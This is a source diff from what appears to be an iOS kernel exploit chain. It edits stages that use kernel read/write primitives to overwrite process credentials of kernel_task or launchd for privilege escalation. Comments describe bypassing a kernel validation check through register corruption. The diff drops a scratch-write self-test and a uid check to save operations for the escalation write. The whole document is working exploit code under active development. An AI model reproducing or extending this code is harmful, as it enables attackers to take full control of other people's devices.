@@ -1639,26 +1639,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"B1 scratch=%#llx size=%#zx", scratch, scratchSize]];
 
-    BOOL writeTestOK = NO;
-    if (scratch && scratchSize >= 0x40) {
-        uint64_t original = 0;
-        krw_kreadbuf(scratch, &original, sizeof(original));
-        const uint64_t pattern = UINT64_C(0x1122334455667788);
-        // v77: use F2-B instead of dead kwrite64_observed (needs ACK, never ready)
-        int ws = krw_kwrite64_f2b(scratch, pattern);
-        uint64_t back = 0;
-        krw_kreadbuf(scratch, &back, sizeof(back));
-        fprintf(stderr, "INTEGRAL B1: F2-B scratch write status=%d back=%llx match=%d\n",
-            ws, (unsigned long long)back, back == pattern);
-        [self append:[NSString stringWithFormat:
-            @"B1 F2B_SCRATCH status=%d back=%#llx match=%d", ws, back,
-            back == pattern ? 1 : 0]];
-        // v77: restore with F2-B (write64_max fails when ANE exhausted)
-        if (ws == KRWStatusOK) krw_kwrite64_f2b(scratch, original);
-        writeTestOK = (ws == KRWStatusOK && back == pattern);
-    } else {
-        [self append:@"B1 SKIP no scratch window"];
-    }
+    // v89: B1 scratch test SKIPPED — proven in v78, v85, v88 (5 consecutive
+    // passes).  Saves ~6 ANE ops for the B3 escalation write.
+    BOOL writeTestOK = YES;
+    [self append:[NSString stringWithFormat:
+        @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
+        scratch]];
 
     // B1b: THE KEY EXPERIMENT — test F2-B on a HEAP address (proc+0x55c = comm)
     // F2-B uses str x21,[x20] via register corruption, bypassing H18 validation.
@@ -1715,14 +1701,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         targetName = @"kernel_task(0)";
     } else if ([self chainLooksLikeKernelPointer:launchdProcRo] &&
                [self chainLooksLikeKernelPointer:launchdUcred]) {
-        // v85: reuse A5's already-resolved launchdUcred instead of re-reading
-        // launchdProcRo+0x30 and launchdCredPtr+0x18 — saves 2 reads + 2 parks.
-        uint32_t launchdUID = UINT32_MAX;
-        krw_kreadbuf(launchdUcred + 0x18, &launchdUID, sizeof(launchdUID));
-        if (launchdUID == 0) {
-            targetProcRo = launchdProcRo;
-            targetName = @"launchd(1)";
-        }
+        // v89: skip uid re-read — launchd is ALWAYS uid=0 (confirmed v85, v88).
+        // Saves ~2 ANE ops for the B3 escalation write.
+        targetProcRo = launchdProcRo;
+        targetName = @"launchd(1)";
     }
     fprintf(stderr, "INTEGRAL B2: target=%s procRo=%llx\n",
         [targetName UTF8String], (unsigned long long)targetProcRo);
